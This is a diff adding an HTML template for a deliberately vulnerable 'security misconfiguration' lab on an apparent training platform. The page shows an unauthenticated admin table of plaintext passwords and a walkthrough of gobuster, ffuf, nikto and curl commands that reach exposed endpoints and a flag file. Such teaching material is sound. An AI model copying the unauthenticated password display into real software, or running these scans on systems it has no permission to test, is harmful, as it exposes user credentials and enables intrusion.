@@ -1,0 +1,126 @@
+{% extends "base.html" %}
+{% block title %}安全配置错误 – HackLabs{% endblock %}
+{% block content %}
+<div class="p-6 max-w-3xl mx-auto">
+  {% include '_lab_header.html' %}
+
+  {% if admin %}
+  <div class="hl-card mb-4 overflow-x-auto">
+    <div class="text-xs font-semibold mb-3" style="color:#ef4444" data-i18n="misconfig_admin_panel">管理面板 — 无需认证</div>
+    <table class="hl-table">
+      <thead><tr><th>ID</th><th>用户名</th><th>邮箱</th><th>角色</th><th>密码 (明文)</th><th>MD5</th></tr></thead>
+      <tbody>
+        {% for u in users %}
+        <tr>
+          <td>{{ u['id'] }}</td>
+          <td style="color:var(--hl-primary)">{{ u['username'] }}</td>
+          <td>{{ u['email'] }}</td>
+          <td><span class="{% if u['role']=='admin' %}text-red-500{% elif u['role']=='manager' %}text-yellow-500{% else %}text-blue-400{% endif %}">{{ u['role'] }}</span></td>
+          <td class="font-bold text-yellow-500">{{ u['password_plain'] }}</td>
+          <td class="text-gray-400">{{ u['password_md5'] }}</td>
+        </tr>
+        {% endfor %}
+      </tbody>
+    </table>
+  </div>
+  {% endif %}
+
+  <div class="hl-card mb-4">
+    <div class="text-xs font-semibold uppercase tracking-wider mb-3" style="color:var(--hl-primary)" data-i18n="misconfig_title">检测到的不安全配置</div>
+    <p class="text-xs text-gray-400 mb-3">此服务器暴露了多个敏感资源，且没有任何认证机制或访问控制。使用目录模糊测试来发现它们，并获取服务器上隐藏的 flag。</p>
+    <ul class="space-y-2 text-sm text-gray-700 dark:text-gray-300">
+      <li class="flex items-start gap-2"><i class="ph ph-warning text-red-400 mt-0.5 flex-shrink-0"></i><span data-i18n="misconfig_item1">管理面板无需认证即可访问 (<code>/admin</code>)</span></li>
+      <li class="flex items-start gap-2"><i class="ph ph-warning text-orange-400 mt-0.5 flex-shrink-0"></i><span data-i18n="misconfig_item2">Git 仓库公开暴露 (<code>/.git/config</code>)</span></li>
+      <li class="flex items-start gap-2"><i class="ph ph-warning text-yellow-400 mt-0.5 flex-shrink-0"></i><span data-i18n="misconfig_item3">错误页面显示完整的服务器堆栈跟踪 (<code>/debug/error</code>)</span></li>
+      <li class="flex items-start gap-2"><i class="ph ph-warning text-yellow-400 mt-0.5 flex-shrink-0"></i><span data-i18n="misconfig_item4">内部用户 API 无需认证 (<code>/api/users</code>)</span></li>
+      <li class="flex items-start gap-2"><i class="ph ph-warning text-red-400 mt-0.5 flex-shrink-0"></i><span><code>/secrets</code> 启用了目录列表 — 暴露内部敏感服务器文件</span></li>
+    </ul>
+    <p class="text-xs text-gray-400 mt-4"><i class="ph ph-flag text-green-500"></i> <strong class="text-green-500">目标：</strong> 通过目录模糊测试找到并访问服务器上隐藏的 flag 文件。</p>
+  </div>
+</div>
+
+<div id="resolution-data" class="hidden">
+  <div class="lang-content" data-lang="es">
+    <h3>漏洞利用步骤</h3>
+    <ol>
+      <li>使用 <strong>gobuster</strong> 或 <strong>ffuf</strong> 进行目录扫描，发现暴露的端点：</li>
+    </ol>
+    <pre><code class="language-bash">gobuster dir -u {{ target_base }} \
+  -w /usr/share/wordlists/dirb/common.txt \
+  -x txt,json,git,html \
+  --no-error -q
+
+ffuf -u {{ target_base }}/FUZZ \
+  -w /usr/share/seclists/Discovery/Web-Content/common.txt \
+  -mc 200,301,302,403 -t 50</code></pre>
+    <ol start="2">
+      <li>扫描发现 <code>/secrets</code> (HTTP 200)。在浏览器中访问该 URL。</li>
+      <li>服务器启用了 <strong>目录列表</strong>：你将看到托管文件的索引，包括 <code>A05-flag.txt</code>。</li>
+      <li>点击 <code>A05-flag.txt</code> 直接在浏览器中读取，获取 flag。</li>
+    </ol>
+    <pre><code class="language-bash"># 命令行替代方式：
+  curl {{ target_base }}/secrets/A05-flag.txt</code></pre>
+    <ol start="5">
+      <li>探索其他发现的端点：</li>
+    </ol>
+    <pre><code class="language-bash"># 无认证的管理面板
+curl {{ target_base }}/admin
+
+# 内部用户 API
+curl {{ target_base }}/api/users
+
+# 暴露的 Git 仓库
+curl {{ target_base }}/.git/config
+
+# 完整的服务器堆栈跟踪
+curl {{ target_base }}/debug/error
+
+# 审计安全响应头
+nikto -h {{ target_base }}
+curl -I {{ target_base }}/</code></pre>
+    <h3>工具</h3>
+    <div><span class="tools-badge">gobuster</span> <span class="tools-badge">ffuf</span> <span class="tools-badge">nikto</span> <span class="tools-badge">curl</span> <span class="tools-badge">Burp Suite</span></div>
+  </div>
+  <div class="lang-content" data-lang="en" style="display:none">
+    <h3>漏洞利用步骤</h3>
+    <ol>
+      <li>使用 <strong>gobuster</strong> 或 <strong>ffuf</strong> 进行目录扫描，发现暴露的端点：</li>
+    </ol>
+    <pre><code class="language-bash">gobuster dir -u {{ target_base }} \
+  -w /usr/share/wordlists/dirb/common.txt \
+  -x txt,json,git,html \
+  --no-error -q
+
+ffuf -u {{ target_base }}/FUZZ \
+  -w /usr/share/seclists/Discovery/Web-Content/common.txt \
+  -mc 200,301,302,403 -t 50</code></pre>
+    <ol start="2">
+      <li>扫描发现 <code>/secrets</code> (HTTP 200)。在浏览器中访问该 URL。</li>
+      <li>服务器启用了 <strong>目录列表</strong>：你将看到托管文件的索引，包括 <code>A05-flag.txt</code>。</li>
+      <li>点击 <code>A05-flag.txt</code> 直接在浏览器中读取，获取 flag。</li>
+    </ol>
+    <pre><code class="language-bash"># 命令行替代方式：
+  curl {{ target_base }}/secrets/A05-flag.txt</code></pre>
+    <ol start="5">
+      <li>探索其他发现的端点：</li>
+    </ol>
+    <pre><code class="language-bash"># 无认证的管理面板
+curl {{ target_base }}/admin
+
+# 内部用户 API
+curl {{ target_base }}/api/users
+
+# 暴露的 Git 仓库
+curl {{ target_base }}/.git/config
+
+# 完整的服务器堆栈跟踪
+curl {{ target_base }}/debug/error
+
+# 审计安全响应头
+nikto -h {{ target_base }}
+curl -I {{ target_base }}/</code></pre>
+    <h3>工具</h3>
+    <div><span class="tools-badge">gobuster</span> <span class="tools-badge">ffuf</span> <span class="tools-badge">nikto</span> <span class="tools-badge">curl</span> <span class="tools-badge">Burp Suite</span></div>
+  </div>
+</div>
+{% endblock %}
